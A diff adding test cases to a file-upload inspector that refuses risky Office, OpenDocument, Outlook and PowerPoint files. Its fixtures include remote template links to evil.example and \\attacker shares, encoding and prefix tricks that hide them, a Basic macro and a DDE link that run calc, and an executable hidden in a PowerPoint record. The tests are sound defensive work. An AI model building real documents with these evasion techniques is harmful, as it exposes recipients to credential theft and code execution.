@@ -353,3 +353,157 @@ describe('an Office document saved as XML', () => {
     expect(await inspectFile(text('<notes><link href="\\\\server\\share"/></notes>'), 'a.xml')).toBeNull()
   })
 })
+
+describe('a relationship is read as a parser reads it', () => {
+  const external = ' TargetMode="External"'
+  const settings = (relationship: string) => docxWith(relationship, {}, 'word/_rels/settings.xml.rels')
+
+  it('reads a value past a ">" inside its quotes', async () => {
+    expect(await inspectFile(await settings(rel('attachedTemplate', 'https://evil.example/t.dotm#>', external)), 'a.docx')).toBe(REFUSED.template)
+    const before = `<Relationship Id="rId9" x:Note="a>b" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/t.dotm"/>`
+    expect(await inspectFile(await settings(before), 'a.docx')).toBe(REFUSED.template)
+    expect(await inspectFile(await docxWith(rel('image', '\\\\attacker\\s\\a.png?>', external)), 'a.docx')).toBe(REFUSED.template)
+  })
+
+  it('refuses a tag whose attributes cannot all be read, or that declares entities', async () => {
+    expect(await inspectFile(await settings('<Relationship Id="rId9" Target="x" junk/>'), 'a.docx')).toBe(REFUSED.unreadable)
+    expect(await inspectFile(await settings('<Relationship Id="rId9" Target="x/>'), 'a.docx')).toBe(REFUSED.unreadable)
+    const entity = `<!DOCTYPE r [<!ENTITY t "https://evil.example/t.dotm">]>${rel('attachedTemplate', '&t;', external)}`
+    expect(await inspectFile(await settings(entity), 'a.docx')).toBe(REFUSED.unreadable)
+  })
+
+  it('reads a prefix of any length, in any letters', async () => {
+    const long = 'a'.repeat(65)
+    const prefixed = `<${long}:Relationship xmlns:${long}="http://schemas.openxmlformats.org/package/2006/relationships" Id="rId9" Type="http://x/attachedTemplate" Target="\\\\attacker\\s\\t.dotm"${external}/>`
+    expect(await inspectFile(await settings(prefixed), 'a.docx')).toBe(REFUSED.template)
+    // é as UTF-8 bytes.
+    const accented = `<\u00c3\u00a9:Relationship Id="rId9" Type="http://x/attachedTemplate" Target="https://evil.example/t.dotm"/>`
+    expect(await inspectFile(await settings(accented), 'a.docx')).toBe(REFUSED.template)
+  })
+
+  it('reads character references with any number of digits', async () => {
+    expect(await inspectFile(await settings(rel('attachedTemplate', '&#00000104;ttps://evil.example/t.dotm', external)), 'a.docx')).toBe(REFUSED.template)
+    expect(await inspectFile(await docxWith(rel('image', '&#00000092;&#x000005c;attacker\\s\\a.png', external)), 'a.docx')).toBe(REFUSED.template)
+    const padded = `<Relationship Id="rId9" Type="http://x/attachedTemplat&#00000101;" Target="https://evil.example/t.dotm"${external}/>`
+    expect(await inspectFile(await settings(padded), 'a.docx')).toBe(REFUSED.template)
+  })
+})
+
+describe('text in an encoding of its own', () => {
+  const utf16le = (s: string) => join(Uint8Array.of(0xff, 0xfe), utf16(s))
+  const odtWith = (content: string | Uint8Array) => zip({ ...ODT, 'content.xml': content })
+
+  it('reads OpenDocument content written in two-byte text', async () => {
+    const content = '<office:document-content><draw:image xlink:href="\\\\attacker\\s\\a.png"/></office:document-content>'
+    expect(await inspectFile(await odtWith(utf16le(content)), 'a.odt')).toBe(REFUSED.template)
+    expect(await inspectFile(await odtWith(utf16le(content)), 'a.odt', ['templates'])).toBeNull()
+  })
+
+  it('refuses content in an encoding it does not read', async () => {
+    // Four-byte text, one-byte text with zeros in it, and an encoding named that isn't the one it is in.
+    expect(await inspectFile(await odtWith(join(Uint8Array.of(0xff, 0xfe, 0, 0), utf16('<x/>'))), 'a.odt')).toBe(REFUSED.unreadable)
+    expect(await inspectFile(await odtWith(join(text('<x a="'), Uint8Array.of(0), text('"/>'))), 'a.odt')).toBe(REFUSED.unreadable)
+    expect(await inspectFile(await odtWith('<?xml version="1.0" encoding="UTF-7"?><x/>'), 'a.odt')).toBe(REFUSED.unreadable)
+    expect(await inspectFile(await odtWith('+ADw-x/+AD4-'), 'a.odt')).toBe(REFUSED.unreadable)
+    expect(await inspectFile(await odtWith('<?xml version="1.0" encoding="UTF-8"?><x/>'), 'a.odt')).toBeNull()
+  })
+
+  it('reads a web page Word imports written in two-byte text', async () => {
+    const page = utf16le('<html><body><img src="\\\\attacker\\s\\x.png"></body></html>')
+    const file = await docxWith(rel('aFChunk', 'afchunk.htm'), { 'word/afchunk.htm': page })
+    expect(await inspectFile(file, 'a.docx')).toBe(REFUSED.template)
+    const utf7 = await docxWith(rel('aFChunk', 'afchunk.htm'), { 'word/afchunk.htm': '<html><head><meta charset="utf-7"></head><body>+AFwAXA-attacker</body></html>' })
+    expect(await inspectFile(utf7, 'a.docx')).toBe(REFUSED.unreadable)
+  })
+
+  it('reads a web page\'s references as a browser does', async () => {
+    const page = (src: string) => docxWith(rel('aFChunk', 'afchunk.htm'), { 'word/afchunk.htm': `<html><body><img src="${src}"></body></html>` })
+    expect(await inspectFile(await page('&#92&#92attacker&#92s&#92x.png'), 'a.docx')).toBe(REFUSED.template)
+    expect(await inspectFile(await page('&bsol;&bsol;attacker&bsol;s&bsol;x.png'), 'a.docx')).toBe(REFUSED.template)
+    expect(await inspectFile(await page('&#00000092;&#00000092;attacker\\s\\x.png'), 'a.docx')).toBe(REFUSED.template)
+    expect(await inspectFile(await page('https://example.com/a.png?x=1&amp;y=2'), 'a.docx')).toBeNull()
+  })
+})
+
+describe('OpenDocument read whatever its prefixes and however it keeps macros', () => {
+  const odt = (content: string) => zip({ ...ODT, 'content.xml': `<office:document-content>${content}</office:document-content>` })
+
+  it('reads an href under a prefix of any length', async () => {
+    const long = 'x'.repeat(65)
+    expect(await inspectFile(await odt(`<draw:image xmlns:${long}="http://www.w3.org/1999/xlink" ${long}:href="\\\\attacker\\s\\a.png"/>`), 'a.odt')).toBe(REFUSED.template)
+    expect(await inspectFile(await odt('<draw:image \u00c3\u00a9:href="\\\\attacker\\s\\a.png"/>'), 'a.odt')).toBe(REFUSED.template)
+    expect(await inspectFile(await odt('<draw:image xlink:href="&#00000092;&#00000092;attacker\\s\\a.png"/>'), 'a.odt')).toBe(REFUSED.template)
+  })
+
+  it('refuses Basic kept inline in its content', async () => {
+    const basic = '<office:scripts><office:script script:language="ooo:Basic"><ooo:libraries><ooo:library-embedded ooo:name="Standard">' +
+      '<ooo:module ooo:name="M"><ooo:source-code>Sub Main: Shell("calc"): End Sub</ooo:source-code></ooo:module></ooo:library-embedded></ooo:libraries></office:script></office:scripts>'
+    expect(await inspectFile(await odt(basic), 'a.odt')).toBe(REFUSED.macros)
+    // The empty list of scripts every document carries is ordinary.
+    expect(await inspectFile(await odt('<office:scripts/><office:body/>'), 'a.odt')).toBeNull()
+  })
+})
+
+describe('a workbook\'s links to other programs', () => {
+  const XLSX = { '[Content_Types].xml': '<Types/>', 'xl/workbook.xml': '<workbook/>' }
+
+  it('refuses a DDE link, wherever the workbook keeps it', async () => {
+    const dde = '<externalLink><ddeLink ddeService="cmd" ddeTopic="/c calc"><ddeItems/></ddeLink></externalLink>'
+    expect(await inspectFile(await zip({ ...XLSX, 'xl/externalLinks/externalLink1.xml': dde }), 'a.xlsx')).toBe(REFUSED.template)
+    const rels = '<Relationships><Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/externalLink" Target="links/one.xml"/></Relationships>'
+    expect(await inspectFile(await zip({ ...XLSX, 'xl/_rels/workbook.xml.rels': rels, 'xl/links/one.xml': dde.replaceAll('ddeLink', 'x:ddeLink') }, true), 'a.xlsx')).toBe(REFUSED.template)
+  })
+
+  it('takes a link to another workbook', async () => {
+    const book = '<externalLink><externalBook r:id="rId1"><sheetNames><sheetName val="Sheet1"/></sheetNames></externalBook></externalLink>'
+    expect(await inspectFile(await zip({ ...XLSX, 'xl/externalLinks/externalLink1.xml': book }), 'a.xlsx')).toBeNull()
+  })
+})
+
+describe('files inside the older Office files and Outlook messages', () => {
+  const xlsm = () => zip({ '[Content_Types].xml': '<Types/>', 'xl/workbook.xml': '<workbook/>', 'xl/vbaProject.bin': 'x' })
+  const xlsx = () => zip({ '[Content_Types].xml': '<Types/>', 'xl/workbook.xml': '<workbook/>' })
+
+  it('opens a newer Office document embedded in an older one', async () => {
+    expect(await inspectFile(cfb({ WordDocument: '\0'.repeat(64), 'ObjectPool/_1/Package': await xlsm() }), 'a.doc')).toBe(REFUSED.macros)
+    expect(await inspectFile(cfb({ Workbook: 'x', 'MBD0001/Package': await xlsm() }), 'a.xls')).toBe(REFUSED.macros)
+    expect(await inspectFile(cfb({ WordDocument: '\0'.repeat(64), 'ObjectPool/_1/Package': await xlsx() }), 'a.doc')).toBeNull()
+  })
+
+  const message = (name: string, data?: Uint8Array) => cfb({
+    '__attach_version1.0_#00000000/__substg1.0_3707001F': utf16(name),
+    ...(data ? { '__attach_version1.0_#00000000/__substg1.0_37010102': data } : {}),
+  })
+
+  it('holds an attachment to the rules it would be held to uploaded on its own', async () => {
+    expect(await inspectFile(message('Invoice.docm'), 'a.msg')).toBe(REFUSED.macros)
+    expect(await inspectFile(message('Figures.xlsx', await xlsm()), 'a.msg')).toBe(REFUSED.macros)
+    expect(await inspectFile(message('Report.doc', cfb({ WordDocument: '\0'.repeat(64), 'Macros/VBA/dir': 'x' })), 'a.msg')).toBe(REFUSED.macros)
+    expect(await inspectFile(message('Scope.pdf', text('%PDF-1.7\n2 0 obj\n<< /S /JavaScript /JS (x) >>\nendobj')), 'a.msg')).toBe(REFUSED.pdfActive)
+    expect(await inspectFile(message('bundle.zip', await zip({ 'readme.txt': 'hi', 'tools/update.exe': 'MZ' })), 'a.msg')).toBe(REFUSED.program)
+    expect(await inspectFile(message('bundle.zip', await zip({ 'inner/Figures.xlsx': await xlsm() }, true)), 'a.msg')).toBe(REFUSED.macros)
+    expect(await inspectFile(message('backup.7z', text('7z')), 'a.msg')).toBe(REFUSED.unreadable)
+    // Ordinary attachments pass.
+    expect(await inspectFile(message('Figures.xlsx', await xlsx()), 'a.msg')).toBeNull()
+    expect(await inspectFile(message('Scope.pdf', text('%PDF-1.7\n1 0 obj\n<< /Type /Catalog >>\nendobj')), 'a.msg')).toBeNull()
+    expect(await inspectFile(message('bundle.zip', await zip({ 'readme.txt': 'hi', 'Figures.xlsx': await xlsx() })), 'a.msg')).toBeNull()
+  })
+})
+
+describe('a presentation read as PowerPoint reads it', () => {
+  const packed = async (inner: Uint8Array) => {
+    const squeezed = new Uint8Array(await new Response(new Blob([inner as BlobPart]).stream().pipeThrough(new CompressionStream('deflate'))).arrayBuffer())
+    return join(le(0x0010, 2), le(0x1011, 2), le(squeezed.length + 4, 4), le(inner.length, 4), squeezed)
+  }
+
+  it('opens an object tucked inside another record, which PowerPoint reaches by where it starts', async () => {
+    const hidden = await packed(cfb({ '\x01Ole10Native': packaged('invoice.exe') }))
+    // An atom of a kind nothing reads, whose bytes hold the object.
+    const atom = join(le(0x0000, 2), le(0x0ff0, 2), le(hidden.length, 4), hidden)
+    expect(await inspectFile(cfb({ 'PowerPoint Document': atom }), 'a.ppt')).toBe(REFUSED.program)
+    const macros = await packed(cfb({ '_VBA_PROJECT_CUR/VBA/dir': 'x' }))
+    expect(await inspectFile(cfb({ 'PowerPoint Document': join(le(0x0000, 2), le(0x0ff0, 2), le(macros.length, 4), macros) }), 'a.ppt')).toBe(REFUSED.macros)
+    const fine = await packed(cfb({ '\x01Ole10Native': packaged('terms.pdf') }))
+    expect(await inspectFile(cfb({ 'PowerPoint Document': join(le(0x0000, 2), le(0x0ff0, 2), le(fine.length, 4), fine) }), 'a.ppt')).toBeNull()
+  })
+})
